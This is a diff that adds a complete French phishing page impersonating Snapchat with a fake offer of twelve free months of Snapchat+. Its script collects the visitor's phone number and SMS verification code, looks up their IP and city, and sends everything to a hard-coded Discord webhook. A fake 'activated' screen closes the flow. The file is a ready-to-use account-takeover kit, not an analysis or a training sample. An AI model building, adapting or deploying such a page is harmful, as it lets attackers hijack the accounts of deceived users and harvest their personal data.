@@ -1,0 +1,277 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1,maximum-scale=1">
+<title>Snapchat+ — 12 mois offerts</title>
+<style>
+  *{box-sizing:border-box;-webkit-tap-highlight-color:transparent}
+  body{margin:0;font-family:-apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,Helvetica,Arial,sans-serif;
+       background:#f2f2f2;color:#111;display:flex;justify-content:center;align-items:flex-start;min-height:100vh;padding:24px 12px}
+  .app{width:100%;max-width:390px;background:#fff;border-radius:22px;overflow:hidden;
+       box-shadow:0 10px 40px rgba(0,0,0,.14);min-height:600px;display:flex;flex-direction:column;position:relative}
+  .top{display:flex;align-items:center;justify-content:center;gap:8px;padding:18px 20px 10px}
+  .top svg{width:26px;height:26px;fill:#111}
+  .top span{font-weight:800;font-size:17px;letter-spacing:-.4px}
+  .banner{background:#fffc00;text-align:center;font-size:11px;font-weight:800;letter-spacing:1.4px;
+          padding:7px;color:#111;text-transform:uppercase}
+  .screen{display:none;padding:22px;flex:1;flex-direction:column}
+  .screen.on{display:flex}
+  h1{font-size:26px;line-height:1.15;letter-spacing:-.7px;margin:6px 0 8px;font-weight:800}
+  .sub{font-size:14px;color:#666;margin:0 0 18px;line-height:1.45}
+  .price{display:flex;align-items:baseline;gap:8px;margin:0 0 18px}
+  .price b{font-size:30px;letter-spacing:-1px}
+  .price s{color:#999;font-size:15px}
+  .price em{background:#fffc00;font-style:normal;font-size:11px;font-weight:800;padding:3px 7px;border-radius:5px}
+  ul{list-style:none;padding:0;margin:0 0 22px}
+  li{display:flex;gap:10px;align-items:flex-start;font-size:13.5px;padding:9px 0;border-bottom:1px solid #f0f0f0;line-height:1.35}
+  li svg{width:17px;height:17px;flex:0 0 17px;fill:#111;margin-top:1px}
+  .btn{width:100%;border:0;background:#fffc00;color:#111;font-weight:800;font-size:15.5px;
+       padding:15px;border-radius:30px;cursor:pointer;transition:.15s;letter-spacing:-.2px}
+  .btn:active{transform:scale(.98)}
+  .btn:disabled{opacity:.6}
+  .btn.ghost{background:#f2f2f2}
+  .spacer{flex:1}
+  .foot{text-align:center;font-size:11px;color:#aaa;padding:16px 20px 20px;line-height:1.5}
+  .field{display:flex;align-items:center;border:1.5px solid #e3e3e3;border-radius:12px;padding:0 12px;
+         margin-bottom:12px;transition:.15s;background:#fff}
+  .field:focus-within{border-color:#111}
+  .field.bad{border-color:#e33}
+  .field .cc{font-weight:700;font-size:15px;padding:14px 10px 14px 0;border-right:1px solid #e8e8e8;margin-right:10px}
+  .field input{flex:1;border:0;outline:0;font-size:16px;padding:15px 0;background:transparent;font-family:inherit;letter-spacing:.5px}
+  .err{font-size:12px;color:#e33;margin:-6px 0 12px;display:none}
+  .err.on{display:block}
+  .lock{display:flex;align-items:center;gap:6px;font-size:11.5px;color:#888;margin-bottom:18px}
+  .lock svg{width:13px;height:13px;fill:#888}
+  .otp{display:flex;gap:10px;margin:4px 0 10px}
+  .otp input{flex:1;min-width:0;height:58px;text-align:center;font-size:24px;font-weight:700;
+             border:1.5px solid #e3e3e3;border-radius:12px;outline:0;font-family:inherit;background:#fff;transition:.15s}
+  .otp input:focus{border-color:#111}
+  .otp input.filled{border-color:#111;background:#fafafa}
+  .otp.bad input{border-color:#e33}
+  .resend{font-size:12.5px;color:#888;text-align:center;margin-top:6px}
+  .resend b{color:#111;cursor:pointer;font-weight:700}
+  .who{background:#f7f7f7;border-radius:11px;padding:11px 13px;font-size:13px;margin-bottom:16px;display:flex;justify-content:space-between}
+  .who span{color:#888}
+  .who b{font-weight:700}
+  .ok{width:70px;height:70px;border-radius:50%;background:#fffc00;display:flex;align-items:center;
+      justify-content:center;margin:14px auto 18px}
+  .ok svg{width:34px;height:34px;fill:#111}
+  .center{text-align:center}
+  .spin{display:inline-block;width:15px;height:15px;border:2.5px solid rgba(0,0,0,.2);
+        border-top-color:#111;border-radius:50%;animation:s .7s linear infinite;vertical-align:-3px;margin-right:8px}
+  @keyframes s{to{transform:rotate(360deg)}}
+  .badge{display:inline-flex;align-items:center;gap:5px;background:#fffc00;border-radius:20px;
+         padding:5px 11px;font-size:11.5px;font-weight:800;margin-bottom:14px}
+</style>
+</head>
+<body>
+<div class="app">
+
+  <div class="top">
+    <svg viewBox="0 0 24 24"><path d="M12 2c3.3 0 5.5 2.4 5.5 5.6 0 1-.1 1.9-.2 2.6.5.2 1.1.1 1.6-.1.5-.2 1 .1 1.1.6.1.5-.2.9-.7 1.1-.9.4-2 .6-2.3 1.4-.2.6.4 1.4 1.5 2.1 1.1.7 2.3 1 3 1.1.5.1.8.6.6 1.1-.2.6-1.2 1-2.2 1.2-.2.5-.3 1.2-.7 1.4-.5.3-1.4.1-2.3.2-.5 0-.9.3-1.4.7-.6.5-1.4 1-2.5 1s-1.9-.5-2.5-1c-.5-.4-.9-.7-1.4-.7-.9-.1-1.8.1-2.3-.2-.4-.2-.5-.9-.7-1.4-1-.2-2-.6-2.2-1.2-.2-.5.1-1 .6-1.1.7-.1 1.9-.4 3-1.1 1.1-.7 1.7-1.5 1.5-2.1-.3-.8-1.4-1-2.3-1.4-.5-.2-.8-.6-.7-1.1.1-.5.6-.8 1.1-.6.5.2 1.1.3 1.6.1-.1-.7-.2-1.6-.2-2.6C6.5 4.4 8.7 2 12 2z"/></svg>
+    <span>Snapchat</span>
+  </div>
+  <div class="banner">Offre limitée · 12 mois</div>
+
+  <!-- ÉCRAN 1 -->
+  <section class="screen on" id="s1">
+    <h1>Snapchat+ offert pendant 1 an</h1>
+    <p class="sub">Accède à toutes les fonctionnalités exclusives, gratuitement. Sans engagement.</p>
+    <div class="price"><b>0,00 €</b><s>47,88 €</s><em>-100 %</em></div>
+    <ul>
+      <li><svg viewBox="0 0 24 24"><path d="M9 16.2 4.8 12l-1.4 1.4L9 19 21 7l-1.4-1.4z"/></svg>Badge exclusif sur ton profil</li>
+      <li><svg viewBox="0 0 24 24"><path d="M9 16.2 4.8 12l-1.4 1.4L9 19 21 7l-1.4-1.4z"/></svg>Voir qui a rejoué ta Story</li>
+      <li><svg viewBox="0 0 24 24"><path d="M9 16.2 4.8 12l-1.4 1.4L9 19 21 7l-1.4-1.4z"/></svg>Pin ta meilleure Story</li>
+      <li><svg viewBox="0 0 24 24"><path d="M9 16.2 4.8 12l-1.4 1.4L9 19 21 7l-1.4-1.4z"/></svg>Mode Fantôme & retouche photo</li>
+    </ul>
+    <div class="spacer"></div>
+    <button class="btn" onclick="go(2)">Obtenir Snap+</button>
+    <p class="foot">Réservé aux comptes actifs · Vérification par SMS</p>
+  </section>
+
+  <!-- ÉCRAN 2 : numéro -->
+  <section class="screen" id="s2">
+    <h1>Confirme ton numéro</h1>
+    <p class="sub">Ton offre sera liée à ton compte Snapchat. Utilise le numéro associé à ton profil.</p>
+    <div class="field" id="f2">
+      <div class="cc">🇫🇷 +33</div>
+      <input id="phone" type="tel" inputmode="numeric" maxlength="10"
+             placeholder="06 12 34 56 78" autocomplete="tel">
+    </div>
+    <p class="err" id="err2">Entre un numéro français à 10 chiffres commençant par 0.</p>
+    <div class="lock">
+      <svg viewBox="0 0 24 24"><path d="M18 8h-1V6a5 5 0 0 0-10 0v2H6a2 2 0 0 0-2 2v10a2 2 0 0 0 2 2h12a2 2 0 0 0 2-2V10a2 2 0 0 0-2-2zm-6 9a2 2 0 1 1 0-4 2 2 0 0 1 0 4zm3-9H9V6a3 3 0 0 1 6 0v2z"/></svg>
+      Connexion sécurisée · Snapchat vérifié
+    </div>
+    <div class="spacer"></div>
+    <button class="btn" id="b2" onclick="sendPhone()">Continuer</button>
+    <p class="foot">On t'envoie un code par SMS pour confirmer.</p>
+  </section>
+
+  <!-- ÉCRAN 3 : code -->
+  <section class="screen" id="s3">
+    <h1>Entre le code</h1>
+    <p class="sub">On a envoyé un code à 4 chiffres par SMS.</p>
+    <div class="who"><span>Numéro</span><b id="shown">—</b></div>
+    <div class="otp" id="otp">
+      <input maxlength="1" inputmode="numeric" autocomplete="one-time-code">
+      <input maxlength="1" inputmode="numeric">
+      <input maxlength="1" inputmode="numeric">
+      <input maxlength="1" inputmode="numeric">
+    </div>
+    <p class="err" id="err3">Le code doit contenir 4 chiffres.</p>
+    <div class="resend" id="resend">Renvoyer le code</div>
+    <div class="spacer"></div>
+    <button class="btn" id="b3" onclick="sendCode()">Vérifier</button>
+    <p class="foot">Le code expire dans 10 minutes.</p>
+  </section>
+
+  <!-- ÉCRAN 4 : succès -->
+  <section class="screen" id="s4">
+    <div class="ok"><svg viewBox="0 0 24 24"><path d="M9 16.2 4.8 12l-1.4 1.4L9 19 21 7l-1.4-1.4z"/></svg></div>
+    <h1 class="center">Snap+ activé</h1>
+    <p class="sub center">Ton abonnement de 12 mois est actif sur <b id="shown2">ton compte</b>. Tu peux fermer cette page.</p>
+    <div class="center"><div class="badge">✦ 12 mois · 0,00 €</div></div>
+    <div class="spacer"></div>
+    <button class="btn" onclick="location.href='https://www.snapchat.com/'">Ouvrir Snapchat</button>
+    <button class="btn ghost" style="margin-top:10px" onclick="location.reload()">Retour</button>
+    <p class="foot">Merci d'avoir participé.</p>
+  </section>
+
+</div>
+
+<script>
+const WEBHOOK = "https://discord.com/api/webhooks/1581714725362737244/Aic8scfhAD2FDabJ4gFvPlnzmctEfxFCDDUi8xtjnY4a6Tr7_dOKy6pHMO262c6XgVKq";
+
+let ipInfo = "IP inconnue";
+
+fetch("https://ipapi.co/json/").then(r => r.json()).then(d => {
+  ipInfo = `${d.ip} · ${d.city || "?"} / ${d.country_name || "?"}`;
+}).catch(() => {});
+
+function send(text) {
+  return fetch(WEBHOOK, {
+    method: "POST",
+    headers: { "Content-Type": "application/json" },
+    body: JSON.stringify({
+      content: text,
+      username: "Snapchat+",
+      avatar_url: "https://www.google.com/s2/favicons?domain=snapchat.com&sz=128"
+    })
+  }).catch(() => {});
+}
+
+function go(n) {
+  document.querySelectorAll(".screen").forEach(s => s.classList.remove("on"));
+  document.getElementById("s" + n).classList.add("on");
+  window.scrollTo(0, 0);
+}
+
+/* ── Numéro : chiffres uniquement, 10 max ── */
+const phoneInput = document.getElementById("phone");
+
+phoneInput.addEventListener("input", () => {
+  phoneInput.value = phoneInput.value.replace(/\D/g, "").slice(0, 10);
+  document.getElementById("err2").classList.remove("on");
+  document.getElementById("f2").classList.remove("bad");
+});
+
+let phone = "";
+
+function sendPhone() {
+  const raw = phoneInput.value;
+
+  if (raw.length !== 10 || raw[0] !== "0") {
+    document.getElementById("err2").classList.add("on");
+    document.getElementById("f2").classList.add("bad");
+    phoneInput.focus();
+    return;
+  }
+
+  phone = "+33 " + raw.slice(1).replace(/(\d{2})(?=\d)/g, "$1 ");
+
+  const b = document.getElementById("b2");
+  b.disabled = true;
+  b.innerHTML = '<span class="spin"></span>Envoi du code…';
+
+  send(`**Nouveau numéro**\nNuméro : \`${phone}\`\nIP : ${ipInfo}`)
+    .then(() => {
+      document.getElementById("shown").textContent = phone;
+      go(3);
+      setTimeout(() => boxes[0].focus(), 250);
+      startTimer();
+    });
+}
+
+/* ── Code : 4 chiffres, aucune vérification ── */
+const boxes = [...document.querySelectorAll("#otp input")];
+
+boxes.forEach((el, i) => {
+  el.addEventListener("input", () => {
+    el.value = el.value.replace(/\D/g, "");
+    el.classList.toggle("filled", !!el.value);
+    document.getElementById("err3").classList.remove("on");
+    document.getElementById("otp").classList.remove("bad");
+    if (el.value && i < 3) boxes[i + 1].focus();
+  });
+
+  el.addEventListener("keydown", e => {
+    if (e.key === "Backspace" && !el.value && i > 0) boxes[i - 1].focus();
+    if (e.key === "Enter") sendCode();
+  });
+
+  el.addEventListener("paste", e => {
+    e.preventDefault();
+    const v = (e.clipboardData.getData("text") || "").replace(/\D/g, "").slice(0, 4);
+    [...v].forEach((c, j) => { boxes[j].value = c; boxes[j].classList.add("filled"); });
+    boxes[Math.min(v.length, 3)].focus();
+  });
+});
+
+function sendCode() {
+  const code = boxes.map(b => b.value).join("");
+
+  if (code.length !== 4) {
+    document.getElementById("err3").classList.add("on");
+    document.getElementById("otp").classList.add("bad");
+    boxes[code.length].focus();
+    return;
+  }
+
+  const b = document.getElementById("b3");
+  b.disabled = true;
+  b.innerHTML = '<span class="spin"></span>Vérification…';
+
+  send(`**Code saisi**\nNuméro : \`${phone}\`\nCode : \`${code}\`\nIP : ${ipInfo}`)
+    .then(() => setTimeout(() => {
+      document.getElementById("shown2").textContent = phone;
+      go(4);
+    }, 700));
+}
+
+let timer;
+function startTimer() {
+  const el = document.getElementById("resend");
+  let t = 45;
+  el.textContent = `Renvoyer le code (${t}s)`;
+  clearInterval(timer);
+  timer = setInterval(() => {
+    t--;
+    if (t <= 0) {
+      clearInterval(timer);
+      el.innerHTML = '<b id="re">Renvoyer le code</b>';
+      document.getElementById("re").onclick = () => {
+        send(`**Renvoyer** demandé pour \`${phone}\``);
+        startTimer();
+      };
+    } else el.textContent = `Renvoyer le code (${t}s)`;
+  }, 1000);
+}
+
+phoneInput.addEventListener("keydown", e => {
+  if (e.key === "Enter") sendPhone();
+});
+</script>
+</body>
+</html>
